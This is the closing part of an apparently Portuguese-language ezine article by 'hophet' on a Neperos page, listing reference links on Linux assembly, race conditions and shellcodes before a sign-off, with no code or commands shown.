+http://www.nlabs.com.br/~hophet/docs/assembly_em_linux.txt
+
+
+More information on Race Conditions:
+
+
+http://www.nlabs.com.br/~hophet/docs/racecond_fd.txt
+http://www.nlabs.com.br/~hophet/docs/racecond_suid.txt
+
+
+More information on Shellcodes:
+
+
+http://guide.motdlabs.org/edicoes/guide01/shellcode.txt
+http://guide.motdlabs.org/edicoes/guide02/shellsemsegredos.txt
+
+
+A big hug for everyone. See you later!!! =]
+
+hophet.
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+DnA 6-7: x86 Assembly Language Tutorial [2/?] by Horsepowr
+DnA Electronic Magazine
+@eZine • 3 years ago
+5 - How to develop robust x86 stashed format string exploit code
+open security
+@eZine • 3 years ago
+House of Pain: A practical approach for an x86-64 ELF virus
+tmp0ut
+@eZine • 1 year ago
+Inline JScript For x86 Cryptography
+valhalla
+@eZine • 10 months ago
+1- Exploiting x86 stack based buffer overflows
+open security
+@eZine • 3 years ago
+Xbox Linux sur une Xbox non pucée/ Xbox Linux sans puce
+xbox
+@Dreamcast • 6 years ago
+Advanced techniques for swing and polyrhytms
+atari
+@DrWatson • 3 years ago
+Advanced demo efx (a short tutorial about st c2p part 1)
+atari
+@DrWatson • 3 years ago
+DnA 9-13: Assembly Tutorial 1
+DnA Electronic Magazine
+@eZine • 3 years ago
+7: Uma pequena introdução ao Assembly
+cogumelo binario
+@eZine • 3 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 12 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 12 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 13 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 18 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
